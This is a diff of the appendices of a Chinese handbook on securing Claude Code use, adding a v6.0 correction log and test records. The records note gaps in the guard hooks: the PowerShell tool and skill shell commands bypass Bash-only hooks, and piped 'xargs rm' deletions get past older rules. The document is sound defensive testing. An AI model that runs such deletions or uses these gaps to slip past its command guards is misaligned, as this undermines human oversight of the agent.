 - [ ] 已評估 v2.1.302／325 的預設值反轉：CI 以 `permission_denials` 判斷結果、沙箱 `autoAllowBashIfSandboxed`、排程 skill 的 `Skill(name)` 規則
 - [ ] Proxy 使用 `HTTPS_PROXY`（不只 `ALL_PROXY`）
 - [ ] `allowManagedHooksOnly`、`disableSkillShellExecution`、MCP 允許清單、`strictKnownMarketplaces` 已設定
@@ -5829,6 +7202,8 @@ Windows 的 Python 預設以 cp950 等系統字碼頁輸出，Claude Code 以 UT
 - [ ] `.claude/`、`CLAUDE.md`、`.mcp.json`、CI workflow 受 CODEOWNERS 保護
 - [ ] `.gitignore` 含 `.claude/settings.local.json`、`CLAUDE.local.md`、`.claude/worktrees/`
 - [ ] PR 範本含 AI 參與揭露
+- [ ] （v6.0）守門 hook 的 matcher 為 `Bash|PowerShell`，且已用探測指令證明會觸發
+- [ ] （v6.0）`check_pr_risk.py` 在 CI 執行，腳本取自基準分支
 
 ### A.3 各閘門的 AI 證據
 
@@ -5843,10 +7218,11 @@ Windows 的 Python 預設以 cp950 等系統字碼頁輸出，Claude Code 以 UT
 - [ ] `--max-turns`、`--max-budget-usd`、`timeout-minutes`、`concurrency`
 - [ ] Claude 的 job 無部署憑證、不能修改 workflow、不能核准或合併
 - [ ] 認證優先使用 OIDC；Action 釘選版本或 SHA
+- [ ] （v6.0）缺少 `structured_output`、`is_error` 為 true、讀不到嚴重度統計時，job 一律失敗
 
 ---
 
-## 附錄 B：指令與旗標速查（查證：v2.1.325 本機 `claude --help`、官方 CLI reference）
+## 附錄 B：指令與旗標速查（查證：v2.1.357 本機 `claude --help`、官方 CLI reference）
 
 ### B.1 互動模式常用指令
 
@@ -5868,6 +7244,10 @@ Windows 的 Python 預設以 cp950 等系統字碼頁輸出，Claude Code 以 UT
 | `/rewind` | 回到先前的 checkpoint |
 | `/code-review [effort] [target] [--fix\|--comment]` | 審查變更；`ultra` 為雲端深度審查 |
 | `/simplify` | 只做清理與簡化 |
+| `/ship`、`/steward` | 🆕 v6.0：提交到開 PR 並看顧；只看顧現有 PR（第 15.3.5 節） |
+| `/eval-builder` | 🆕 v6.0：以歷史 PR 量測審查品質（第 15.5.1 節） |
+| `/doctor prompt-audit` | 🆕 v6.0：檢查指示檔中的過時或衝突內容（第 4.5.3 節） |
+| `/changelog` | 🆕 v6.0：更新內容；舊名 `/release-notes` 仍可用 |
 | `/loop`、`/schedule` | session 內輪詢、雲端排程 |
 | `/skill-doctor` | 已載入但未使用的 skills 與 context 成本 |
 | `/install-github-app` | 安裝 GitHub App 與 workflow |
@@ -5950,7 +7330,7 @@ Windows 的 Python 預設以 cp950 等系統字碼頁輸出，Claude Code 以 UT
 | 沙箱設定 | 第 5.6.1 節 | JSON Schema |
 | `threat-model`、`security-review`、`release-notes`、`security-requirements`、`incident` skills | 第 6.3–6.5、12.3、19.4 節 | frontmatter YAML 解析；plugin validate |
 | `code-reviewer` agent | 第 7.3.1 節 | frontmatter YAML 解析 |
-| `guard_bash.py`、`guard_secrets.py`、`audit_log.py`、`require_test_evidence.py` | 第 8.5–8.7 節 | 69 個假 stdin 測試案例 |
+| `guard_bash.py`、`guard_secrets.py`、`audit_log.py`、`require_test_evidence.py` | 第 8.5–8.7 節 | v4.0：69 個假 stdin 案例；v6.0：57 個案例＋真實 session |
 | `.mcp.json`、MCP 治理、唯讀 DB 帳號 SQL | 第 9.4–9.6 節 | JSON 解析；PostgreSQL 18.6 實跑 |
 | plugin、marketplace | 第 10.2、10.4 節 | `claude plugin validate --strict` |
 | RTM 檢查器 | 第 12.4 節 | 測試資料（3 種情境） |
@@ -5959,7 +7339,11 @@ Windows 的 Python 預設以 cp950 等系統字碼頁輸出，Claude Code 以 UT
 | 安全閘門、Claude 互動／審查／排程、部署 workflows | 第 16.5、17.4、18.6 節 | actionlint＋shellcheck |
 | GitLab CI | 第 17.5 節 | YAML 解析 |
 | Dockerfile、K8s Deployment | 第 18.3、18.4 節 | hadolint、kubeconform `-strict` |
-| 日誌遮罩、告警規則＋單元測試 | 第 19.2、19.5 節 | 樣本日誌、promtool |
+| 日誌遮罩、告警規則＋單元測試 | 第 19.2、19.5 節 | v6.0：遮罩 13 個案例；promtool（v4.0） |
+| 🆕 `check_pr_risk.py`＋workflow | 第 15.6.1 節 | v6.0：17 個案例；YAML 解析 |
+| 🆕 `review_gate.py`、CI 結果解析 | 第 15.5、17.3.1 節 | v6.0：9＋5 個案例 |
+| 🆕 `mcp_tool_diff.py` | 第 9.5.2 節 | v6.0：6 個案例 |
+| 🆕 `.claude/approvals.yml` | 第 15.3.4 節 | YAML 解析；對照官方語法（未在 GitHub 實跑） |
 | managed settings 安全基線 | 第 20.2 節 | JSON Schema |
 | PR 範本、DoR／DoD | 第 2.7、2.8 節 | — |
 
@@ -6061,17 +7445,25 @@ effort: high
 | Agent Teams | <https://code.claude.com/docs/en/agent-teams> |
 | Hooks | <https://code.claude.com/docs/en/hooks> |
 | MCP | <https://code.claude.com/docs/en/mcp> |
-| Plugins | <https://code.claude.com/docs/en/plugins> |
+| Plugins | <https://code.claude.com/docs/en/plugins/overview> |
 | Headless | <https://code.claude.com/docs/en/headless> |
 | CLI reference | <https://code.claude.com/docs/en/cli-reference> |
 | GitHub Actions | <https://code.claude.com/docs/en/github-actions> |
 | GitLab CI/CD | <https://code.claude.com/docs/en/gitlab-ci-cd> |
 | Code Review | <https://code.claude.com/docs/en/code-review> |
+| 🆕 Claude Ship 總覽 | <https://code.claude.com/docs/en/claude-ship> |
+| 🆕 Claude Approvals 政策檔 | <https://code.claude.com/docs/en/approvals-policy> |
+| 🆕 PR Steward 安全性 | <https://code.claude.com/docs/en/pr-steward-security> |
+| 🆕 `/ship` 指令 | <https://code.claude.com/docs/en/ship-command> |
+| 🆕 security-guidance plugin | <https://code.claude.com/docs/en/security-guidance> |
+| 🆕 Claude Security plugin | <https://code.claude.com/docs/en/claude-security> |
 | 企業網路設定 | <https://code.claude.com/docs/en/network-config> |
 | 監控（OpenTelemetry） | <https://code.claude.com/docs/en/monitoring-usage> |
 | Changelog | <https://code.claude.com/docs/en/changelog> |
 | 設定 JSON Schema | <https://json.schemastore.org/claude-code-settings.json> |
 | How Anthropic secures its AI-native SDLC（2026-07-21） | <https://claude.com/blog/how-anthropic-secures-its-ai-native-software-development-lifecycle> |
+
+> 🆕 **v6.0**：上表於 2026-12-24 複查；標示 🆕 者為本版新增。
 
 ### D.2 框架與標準
 
@@ -6080,6 +7472,9 @@ effort: high
 | NIST SSDF（SP 800-218）專案頁 | <https://csrc.nist.gov/projects/ssdf> |
 | OWASP Top 10 for LLM Applications 2025 | <https://genai.owasp.org/llm-top-10/> |
 | OWASP Top 10 for Agentic Applications 2026 | <https://genai.owasp.org/> |
+| 🆕 NIST SP 800-218 Rev. 1（SSDF 1.2 初稿） | <https://csrc.nist.gov/pubs/sp/800/218/r1/ipd> |
+| 🆕 OWASP Secure Coding with AI Cheat Sheet | <https://cheatsheetseries.owasp.org/cheatsheets/Secure_Coding_with_AI_Cheat_Sheet.html> |
+| 🆕 OpenSSF AI 程式助理指示安全指引 | <https://best.openssf.org/Security-Focused-Guide-for-AI-Code-Assistant-Instructions> |
 | OWASP ASVS | <https://owasp.org/www-project-application-security-verification-standard/> |
 | OWASP Top 10:2025 | <https://owasp.org/Top10/> |
 | SLSA | <https://slsa.dev/> |
@@ -6090,7 +7485,8 @@ effort: high
 | 資源 | 連結 |
 | --- | --- |
 | 數位時代〈.claude 資料夾設定指南〉 | <https://www.bnext.com.tw/article/90642/claude-code-folder-config-guide> |
-| everything-claude-code（ECC） | <https://github.com/affaan-m/everything-claude-code> |
+| everything-claude-code（ECC，repo 已更名） | <https://github.com/affaan-m/ECC> |
+| 🆕 AWS Security Blog：AI coding agent 控制框架 | <https://aws.amazon.com/blogs/security/balancing-speed-and-safety-a-control-framework-for-ai-coding-agents/> |
 | Claude Code GitHub Action | <https://github.com/anthropics/claude-code-action> |
 | 同系列〈軟體開發標準程序教學手冊〉 | <https://chihhung.github.io/Blog/posts/%E6%8C%87%E5%BC%95/%E8%A8%AD%E8%A8%88%E9%96%8B%E7%99%BC/%E8%BB%9F%E9%AB%94%E9%96%8B%E7%99%BC%E6%A8%99%E6%BA%96%E7%A8%8B%E5%BA%8Fsoftware-development-standard-process%E6%95%99%E5%AD%B8%E6%89%8B%E5%86%8A/> |
 
@@ -6272,4 +7668,91 @@ effort: high
 
 ---
 
-> **文件維護說明**：本手冊 v4.0 依 Claude Code v2.1.296 查證，v5.0 增補依 v2.1.325 查證。建議每季依第 22.6 節流程（含 22.6.1 預設值反轉檢核）檢視官方 changelog，新增修正紀錄附錄，並遞增版本號。
+## 附錄 H：v6.0 修正紀錄與驗證
+
+> **結論**：v6.0 依 Claude Code v2.1.357（2026-12-24 查證）更正 18 處過時或錯誤的內容，補上 PowerShell、skill 注入指令與 CI 漏報等控制缺口，並新增 Claude Ship 的治理方法。凡需要付費組織、GitHub 實跑或非 Windows 平台的項目，都明確列為**未實測**（H.4）。
+
+### H.1 v5.0 → v6.0 更正
+
+| # | v5.0 記載 | v6.0 更正 | 依據 | 位置 |
+| --- | --- | --- | --- | --- |
+| 1 | `guard_bash.py` 掛在 `"matcher": "Bash"` | 改為 `Bash\|PowerShell`；PowerShell 工具不會觸發 `Bash` matcher | 🧪 實測 | 4.4、8.5.1、10.2 |
+| 2 | `guard_bash.py` 放行 `xargs rm -rf` 等批次刪除 | 新增規則 | 🧪 實測 | 8.5 |
+| 3 | CI 腳本在缺少 `structured_output` 時回報 0 項發現 | 先檢查 `is_error` 與欄位，缺少即失敗 | headless；🧪 實測 | 17.3.1 |
+| 4 | `mask_logs.py` 以系統字碼頁輸出、不遮罩單獨的 API token | 以 UTF-8 位元組輸出；新增 token 與新式居留證號樣式 | 🧪 實測 | 19.2 |
+| 5 | SSDF 1.2 初稿新增實務為 PW.10 | 為 PO.6 與 PS.4 | NIST 初稿 PDF | 2.2 |
+| 6 | `acceptEdits` 自動執行 `mv` | 需要授權 | permission-modes；🧪 實測 | 5.2.3 |
+| 7 | 本機 `/code-review` 不讀 `REVIEW.md` | v2.1.333 起讀取 `origin` 預設分支的版本 | code-review-local | 15.5 |
+| 8 | Code Review 的 check「永遠 neutral」 | neutral 或 skipped；另有可擋合併的 Claude Approvals | code-review、approvals | 15.2、15.3.4 |
+| 9 | subagent 同時上限 20 個 | 64 個；記憶體 4 GB 以下為 32 個（v2.1.349） | sub-agents、env-vars | 7.4、Q7 |
+| 10 | `/loop` 固定間隔任務 7 天到期 | 30 天（v2.1.330） | scheduled-tasks | 17.7 |
+| 11 | 雲端 Routines | 改名為雲端排程任務（v2.1.332） | changelog | 17.7、20.5、Q14 |
+| 12 | FAQ Q3：`claude -p` 的模式依 feature flag 而定 | 一律從 Manual 開始（正文於 v5.0 已更正，FAQ 漏改） | permission-modes | Q3 |
+| 13 | 版本下限建議 2.1.325 | 2.1.347 | changelog；npm dist-tags | 3.1.4、20.2 |
+| 14 | hook 事件約 30 個 | 約 37 個，含 `PreSkillShellCommand`、`Interrupt` | hooks | 8.2 |
+| 15 | 自訂 skill 命名為 `release-notes` | 與內建 `/changelog` 的舊名衝突，建議改名 | changelog | 6.5 |
+| 16 | OSV-Scanner action v2.6.0 | v2.8.1 | GitHub release | 16.5 |
+| 17 | ECC repo 位於 `everything-claude-code` | 更名為 `affaan-m/ECC`；最新 release 仍為 v2.2.3 | GitHub API | 10.6.2、Q17 |
+| 18 | 第 3 章清單表有一個未跳脫的 `\|`，造成欄位錯位 | 已跳脫 | 表格欄數檢查 | 第 3 章清單 |
+
+> 📌 **查證後不成立的推測**（保留紀錄，避免日後重複懷疑）：原本懷疑 `Monitor` 工具會繞過 `Bash` matcher；實測顯示 hook 收到的 `tool_name` 就是 `Bash`，既有腳本有效。
+
+### H.2 v6.0 實測紀錄（2026-12-24，Windows 11、Claude Code v2.1.357、Haiku 5.5）
+
+| # | 測試 | 結果 |
+| --- | --- | --- |
+| 1 | `acceptEdits` 下要求 `mv` | 被拒，檔案未移動；exit 0 |
+| 2 | 允許 `Bash(rm *)`、`Bash(ls *)`，執行 `ls a.txt \| xargs rm` | 被拒 |
+| 3 | `grep -c "c$" a.txt` 與 `grep -c ab a.txt` | 前者被拒，後者執行 |
+| 4 | `"matcher": "Bash(echo *)"` | hook 不觸發，指令照跑 |
+| 5 | matcher `Bash`＋`"if": "Bash(echo *)"` | 被擋，計入 `permission_denials` |
+| 6 | matcher `Bash`，使用 PowerShell 工具 | hook 不觸發 |
+| 7 | matcher `Bash\|PowerShell`＋v6.0 腳本，使用 PowerShell 工具 | 被擋，中文原因可讀 |
+| 8 | skill 的 `!` 指令，只掛 `PreToolUse` | 沒有攔到 |
+| 9 | skill 的 `!` 指令，掛 `PreSkillShellCommand` | 被擋，skill 照常載入 |
+| 10 | 4 支 Python hook 回歸 | v5.0 腳本 43／57；v6.0 腳本 **57／57** |
+| 11 | `check_pr_risk.py` | 17／17 |
+| 12 | `mcp_tool_diff.py` | 6／6 |
+| 13 | `review_gate.py`、CI 結果解析 | 9／9、5／5 |
+| 14 | `mask_logs.py` | 13／13；v5.0 版遇到 emoji 時 exit 1 |
+
+### H.3 先前待驗證項目的現況
+
+| 來源 | 項目 | v6.0 結果 |
+| --- | --- | --- |
+| F.2 #11 | SSDF 1.2 是否定稿 | ⏳ 仍為初稿 |
+| F.2 #10 | schemastore 缺鍵 | 未重新比對 schema；改以官方 settings-reference 檢查本手冊的鍵名（H.5） |
+| G.4 | 沙箱 `autoAllowBashIfSandboxed` 與憑證隱藏 | ⏳ 未實測：原生 Windows 不支援沙箱 |
+| G.4 | 修正版 hook 在 macOS／Linux | ⏳ 未實測：建議於 CI 執行 |
+| G.4 | `engines` 範圍語法、Code Mode 效果、MCP tasks 重送 | ⏳ 未實測 |
+| 其餘 F.2 | GitHub／GitLab 實跑、託管 Code Review、managed 佈署、OTel、plugin eval、Agent Teams | ⏳ 未實測 |
+
+### H.4 v6.0 新增的待驗證項目
+
+| 項目 | 原因 | 建議驗證方式 |
+| --- | --- | --- |
+| Claude Ship 三個元件與 `approvals.yml` 範例 | 需要 Team／Enterprise 組織與 GitHub App | 測試 repo 以 `mode: observe` 執行，並做第 15.3.4 節的四項測試 |
+| `/ship` 不受本機 ask 規則與 managed hook 限制 | 會真的推送並開 PR | 測試 repo 依第 15.3.5 節以假 token 測試 |
+| `/eval-builder` | 需訂閱登入、歷史 PR 並消耗用量 | 選一個有 20 個以上修 bug PR 的 repo |
+| 兩個官方安全 plugin 的偵測能力 | 消耗用量，且結果不具決定性 | 以已知漏洞的歷史 commit 測命中率 |
+| `pr-risk-checklist` workflow 在 GitHub 上執行 | 本次只測腳本並解析 YAML；未執行 actionlint | 測試 repo 開 PR，並用 actionlint 檢查 |
+| 四個只出現在 changelog 的治理鍵 | 官方設定參考尚未收錄格式 | 第 20.2.2 節；每月複查 |
+| 2026-11-30 與 2027-02-16 的預告變更 | 屬未來或分階段生效 | 到期當週在樣本機確認 |
+
+### H.5 格式與連結驗證
+
+| 檢查 | 方法 | 結果 |
+| --- | --- | --- |
+| 目錄錨點 | Hugo 0.151.0 建置後，比對渲染頁所有 `href="#…"` 與標題 `id` | 366 個標題、736 個頁內連結；只有佈景主題的 `#top` 未解析（預期）；順序與本文一致 |
+| 目錄一致性 | 由標題重建目錄，並與 v5.0 目錄比對 | 364 項；v5.0 的項目除附錄 B 標題的版本號外全部保留 |
+| 章節參照 | 內文「第 X.Y 節」「第 N 章」是否存在 | 0 個失效 |
+| 程式區塊 | JSON、YAML 解析；bash `bash -n`；Python `compile` | JSON 47、YAML 14、bash 38、Python 10 個，0 錯誤 |
+| 表格欄數 | 每列儲存格數與表頭相同 | 244 個表格，0 錯誤 |
+| 內嵌腳本 | 9 支 Python 腳本與測試過的檔案逐字比對 | 全部相同 |
+| settings 鍵名 | 39 個 settings 範例對照官方 settings-reference | 1 個未收錄鍵 `allowManagedExcludedCommandsOnly`（第 5.6.3 節），只見於 changelog |
+| 外部連結 | 44 個文件連結逐一請求 | 全部 HTTP 200（部分會轉址） |
+| Markdown 格式 | `check-md.ps1`、`check-toc.ps1`、`test-mermaid-syntax.ps1` | 0 個問題；9 張 Mermaid 圖語法檢查通過 |
+
+---
+
+> **文件維護說明**：本手冊 v4.0 依 Claude Code v2.1.296 查證，v5.0 增補依 v2.1.325 查證，v6.0 依 v2.1.357 查證。建議每季依第 22.6 節流程（含 22.6.1 預設值反轉檢核）檢視官方 changelog，新增修正紀錄附錄，並遞增版本號。
